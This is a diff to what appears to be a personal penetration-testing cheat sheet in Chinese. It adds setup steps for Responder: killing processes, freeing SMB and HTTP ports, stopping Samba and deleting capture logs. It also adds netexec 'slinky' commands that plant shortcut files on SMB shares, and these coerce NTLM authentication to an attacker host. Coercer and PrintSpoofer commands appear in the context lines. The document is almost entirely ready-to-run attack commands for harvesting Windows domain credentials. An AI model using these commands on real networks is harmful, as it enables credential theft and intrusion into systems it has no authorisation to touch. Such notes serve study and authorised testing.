@@ -2205,6 +2205,19 @@ PrintSpoofer64.exe -i -c cmd.exe
 
 00responder!
 
+使用之前 做一些 清理 
+
+# 先找 responder 进程并杀掉
+pkill -f responder
+# 保险：直接释放关键端口
+sudo fuser -k 445/tcp 139/tcp 80/tcp
+# 关掉 samba 服务（kali 自带 smbd 会抢 445）
+sudo systemctl stop smbd nmbd
+
+一键 
+pkill -f responder; sudo systemctl stop smbd nmbd; sudo fuser -k 445/tcp 139/tcp 80/tcp; sudo rm -f /usr/share/responder/logs/*; sudo ss -ltnp | grep -E ':(445|139|80)'
+
+
 sudo responder -I tun0 -v 
 方法一
 
@@ -2226,6 +2239,8 @@ coercer coerce -t $IP -l $KALI -u $USER -p $PASS -d $DOMAIN
 
 方法三 
 
+nxc smb $IP -u "$USER" -p "$PASS" -d $DOMAIN -M slinky -o SERVER=$ATTACKER NAME=@Q4_report
+nxc smb $IP -u "$USER" -p "$PASS" -d $DOMAIN -M slinky -o SERVER=$KALI NAME=anyname
 nxc smb $IP -u "$USER" -p "$PASS" -d $DOMAIN -M slinky -o SERVER=$ATTACKER NAME=@Q4_report
 
 
